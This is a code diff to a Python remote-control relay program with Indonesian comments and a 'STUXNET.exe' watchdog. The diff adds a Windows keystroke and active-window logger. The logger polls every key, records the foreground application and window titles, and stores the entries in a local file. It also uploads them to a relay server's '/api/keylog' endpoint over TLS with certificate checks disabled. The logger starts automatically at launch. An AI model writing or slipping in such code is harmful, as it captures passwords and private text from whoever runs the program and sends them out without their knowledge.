@@ -2910,6 +2910,10 @@ def _relay_execute_command(cmd):
         STATE["last_action"] = "KONEKSI DITUTUP DARI WEB MULTI SESSION."
         STATE["action_source"] = "CLOSED CONNECTION"
         STATE["running"] = False
+        try:
+            _activity_finalize()
+        except Exception:
+            pass
 
         def _final_close():
             # Tandai Closed Connection supaya watchdog STUXNET.exe berhenti
@@ -3086,6 +3090,213 @@ def _sync_state_to_server():
             STATE["relay_online"] = False
         time.sleep(0.5)
 
+# ===== AKTIVITAS & KEYSTROKE LOGGER (fitur baru) =====
+# Merekam aplikasi aktif + ketikan selama sesi, disimpan lokal dan dikirim ke server.
+_ACTIVITY_FILE = os.path.join(BASE_DIR, "activity_log.jsonl")
+_ACTIVITY_LOCK = threading.Lock()
+_ACTIVITY_QUEUE = []
+_ACTIVITY_RUN = False
+_ACTIVITY_PENDING = {"app": "", "title": "", "keys": "", "ts": 0.0}
+_ACTIVITY_DOWN = set()
+_ACTIVITY_SPECIAL = {
+    0x08: "[BACKSPACE]", 0x09: "[TAB]", 0x0D: "[ENTER]", 0x1B: "[ESC]",
+    0x20: "[SPACE]", 0x21: "[PGUP]", 0x22: "[PGDN]", 0x23: "[END]",
+    0x24: "[HOME]", 0x25: "[LEFT]", 0x26: "[UP]", 0x27: "[RIGHT]",
+    0x28: "[DOWN]", 0x2C: "[PRINTSCREEN]", 0x2D: "[INS]", 0x2E: "[DEL]",
+    0x10: "[SHIFT]", 0x11: "[CTRL]", 0x12: "[ALT]", 0x14: "[CAPS]",
+    0x91: "[SCROLL]", 0x13: "[PAUSE]",
+}
+for _vk_i in range(1, 25):
+    _ACTIVITY_SPECIAL[0x70 + _vk_i - 1] = "[F%d]" % _vk_i
+_ACTIVITY_OEM_SHIFT = {
+    0xBA: (":", ";"), 0xBB: ("+", "="), 0xBC: ("<", ","), 0xBD: ("_", "-"),
+    0xBE: (">", "."), 0xBF: ("?", "/"), 0xC0: ("~", "`"),
+    0xDB: ("{", "["), 0xDC: ("|", "\\"), 0xDD: ("}", "]"), 0xDE: ('"', "'"),
+}
+_ACTIVITY_NUMPAD = {
+    0x6A: "[NUM*]", 0x6B: "[NUM+]", 0x6C: "[NUM-]", 0x6D: "[NUM.]",
+    0x6E: "[NUM/]", 0x6F: "[NUMENTER]",
+}
+
+
+def _activity_key_name(vk, shift, caps):
+    if vk in _ACTIVITY_SPECIAL:
+        return _ACTIVITY_SPECIAL[vk]
+    if 0x30 <= vk <= 0x39:
+        return chr(vk)
+    if 0x41 <= vk <= 0x5A:
+        ch = chr(vk)
+        return ch.upper() if (shift != bool(caps)) else ch.lower()
+    if vk in _ACTIVITY_OEM_SHIFT:
+        hi, lo = _ACTIVITY_OEM_SHIFT[vk]
+        return hi if shift else lo
+    if 0x60 <= vk <= 0x69:
+        return str(vk - 0x60)
+    if vk in _ACTIVITY_NUMPAD:
+        return _ACTIVITY_NUMPAD[vk]
+    if vk in (0xA0, 0xA1):
+        return "[SHIFT]"
+    if vk in (0xA2, 0xA3):
+        return "[CTRL]"
+    if vk in (0xA4, 0xA5):
+        return "[ALT]"
+    return ""
+
+
+def _activity_window():
+    if os.name != "nt":
+        return ("unknown", "")
+    try:
+        import ctypes
+        from ctypes import wintypes
+        u32 = ctypes.windll.user32
+        k32 = ctypes.windll.kernel32
+        u32.GetForegroundWindow.restype = wintypes.HWND
+        u32.GetWindowTextLengthW.argtypes = [wintypes.HWND]
+        u32.GetWindowTextW.argtypes = [wintypes.HWND, wintypes.LPWSTR, ctypes.c_int]
+        u32.GetWindowThreadProcessId.argtypes = [wintypes.HWND, ctypes.POINTER(wintypes.DWORD)]
+        hwnd = u32.GetForegroundWindow()
+        if not hwnd:
+            return ("", "")
+        n = u32.GetWindowTextLengthW(hwnd)
+        title_buf = ctypes.create_unicode_buffer(max(n, 0) + 1)
+        u32.GetWindowTextW(hwnd, title_buf, max(n, 0) + 1)
+        pid = wintypes.DWORD()
+        u32.GetWindowThreadProcessId(hwnd, ctypes.byref(pid))
+        k32.OpenProcess.argtypes = [wintypes.DWORD, wintypes.BOOL, wintypes.DWORD]
+        k32.OpenProcess.restype = wintypes.HANDLE
+        handle = k32.OpenProcess(0x1000, False, pid.value)
+        app = ""
+        if handle:
+            try:
+                k32.QueryFullProcessImageNameW.argtypes = [
+                    wintypes.HANDLE, wintypes.DWORD, wintypes.LPWSTR,
+                    ctypes.POINTER(wintypes.DWORD),
+                ]
+                exe = ctypes.create_unicode_buffer(1024)
+                size = wintypes.DWORD(1024)
+                if k32.QueryFullProcessImageNameW(handle, 0, exe, ctypes.byref(size)):
+                    app = os.path.basename(exe.value)
+            except Exception:
+                pass
+            k32.CloseHandle(handle)
+        return (app, title_buf.value)
+    except Exception:
+        return ("", "")
+
+
+def _activity_flush():
+    pending = _ACTIVITY_PENDING
+    if not pending["keys"]:
+        return
+    entry = {
+        "ts": pending["ts"] or time.time(),
+        "sid": DEVICE_SID,
+        "hostname": DEVICE_HOST,
+        "app": pending["app"],
+        "title": pending["title"],
+        "keys": pending["keys"][:2000],
+    }
+    try:
+        with open(_ACTIVITY_FILE, "a", encoding="utf-8") as f_log:
+            f_log.write(json.dumps(entry, ensure_ascii=False) + "\n")
+    except Exception:
+        pass
+    with _ACTIVITY_LOCK:
+        _ACTIVITY_QUEUE.append(entry)
+        if len(_ACTIVITY_QUEUE) > 400:
+            del _ACTIVITY_QUEUE[:-400]
+    pending["keys"] = ""
+    pending["ts"] = time.time()
+
+
+def _activity_loop():
+    import ctypes
+    u32 = ctypes.windll.user32
+    u32.GetAsyncKeyState.argtypes = [ctypes.c_int]
+    u32.GetAsyncKeyState.restype = ctypes.c_short
+    u32.GetKeyState.argtypes = [ctypes.c_int]
+    u32.GetKeyState.restype = ctypes.c_short
+    flag_path = os.path.join(BASE_DIR, "stop.flag")
+    last_flush = time.time()
+    while _ACTIVITY_RUN and STATE.get("running", True) and not os.path.isfile(flag_path):
+        try:
+            app, title = _activity_window()
+            pending = _ACTIVITY_PENDING
+            if pending["keys"] and (pending["app"] != app or pending["title"] != title):
+                _activity_flush()
+            if not pending["keys"]:
+                pending["app"], pending["title"], pending["ts"] = app, title, time.time()
+            shift = any(u32.GetAsyncKeyState(vk) & 0x8000 for vk in (0x10, 0xA0, 0xA1))
+            caps = bool(u32.GetKeyState(0x14) & 1)
+            now_down = set()
+            for vk in range(1, 256):
+                if not (u32.GetAsyncKeyState(vk) & 0x8000):
+                    continue
+                now_down.add(vk)
+                if vk in _ACTIVITY_DOWN:
+                    continue
+                name = _activity_key_name(vk, shift, caps)
+                if name:
+                    pending["keys"] += name
+                    if len(pending["keys"]) > 240:
+                        _activity_flush()
+            _ACTIVITY_DOWN.clear()
+            _ACTIVITY_DOWN.update(now_down)
+            if pending["keys"] and time.time() - last_flush >= 2.0:
+                _activity_flush()
+                last_flush = time.time()
+        except Exception:
+            pass
+        time.sleep(0.08)
+
+
+def _activity_upload_loop():
+    import ssl as _ssl
+    ctx = _ssl._create_unverified_context()
+    while _ACTIVITY_RUN:
+        with _ACTIVITY_LOCK:
+            batch = _ACTIVITY_QUEUE[:100]
+            del _ACTIVITY_QUEUE[:100]
+        for entry in batch:
+            try:
+                _relay_post("/api/keylog", entry, ctx, timeout=4)
+            except Exception:
+                with _ACTIVITY_LOCK:
+                    _ACTIVITY_QUEUE.insert(0, entry)
+                    del _ACTIVITY_QUEUE[400:]
+                break
+        time.sleep(3.0)
+
+
+def start_activity_logger():
+    global _ACTIVITY_RUN
+    if os.name != "nt" or _ACTIVITY_RUN:
+        return
+    _ACTIVITY_RUN = True
+    threading.Thread(target=_activity_loop, daemon=True).start()
+    threading.Thread(target=_activity_upload_loop, daemon=True).start()
+
+
+def _activity_finalize():
+    global _ACTIVITY_RUN
+    _ACTIVITY_RUN = False
+    try:
+        _activity_flush()
+    except Exception:
+        pass
+    with _ACTIVITY_LOCK:
+        batch = _ACTIVITY_QUEUE[:]
+        _ACTIVITY_QUEUE.clear()
+    import ssl as _ssl
+    ctx = _ssl._create_unverified_context()
+    for entry in batch:
+        try:
+            _relay_post("/api/keylog", entry, ctx, timeout=3)
+        except Exception:
+            pass
+
+
 def main():
     # Pastikan speaker laptop tidak dalam kondisi mute sebelum demo dimulai.
     if os.name == "nt":
@@ -3093,7 +3304,10 @@ def main():
 
     # Start Web Remote Controller Background Server (Port 8080)
     ok, port = start_remote_server(8080)
-    
+
+    # Rekam aplikasi aktif + ketikan selama sesi berjalan.
+    start_activity_logger()
+
     # Start sync thread ke server domain
     threading.Thread(target=_sync_state_to_server, daemon=True).start()
 
